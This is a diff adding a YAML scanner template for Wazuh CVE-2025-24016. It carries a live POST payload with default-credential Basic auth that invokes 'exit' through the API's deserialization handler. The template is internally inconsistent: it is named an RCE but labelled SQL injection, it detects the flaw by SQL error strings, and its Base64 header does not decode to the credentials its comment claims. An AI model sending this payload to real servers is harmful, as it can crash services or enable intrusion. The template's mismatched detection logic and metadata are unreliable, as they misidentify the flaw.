@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2235
+CVEId: CVE-2025-24016
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /security/user/authenticate/run_as
+    Headers: |-
+      Authorization: Basic d2F6dXcta3dpTUltUzNjcjM3UDA1MHItOg==  # Base64-encoded "wazuh-wui:MyS3cr37P450r.*-"
+      Content-Type: application/json
+    PostData: |-
+      {
+      "__unhandled_exc__": {
+      "__class__": "exit",
+      "__args__": []
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Wazuh RCE漏洞CVE-2025-24016
+    Description: |-
+      该漏洞允许具有 API 访问权限的远程攻击者（受感染的仪表板、集群中的 Wazuh 服务器或具有受感染代理的某些配置）在服务器上执行任意代码。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: Wazuh RCE漏洞CVE-2025-24016
+  en:
+    Name: Wazuh SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Wazuh
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2025-24016
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
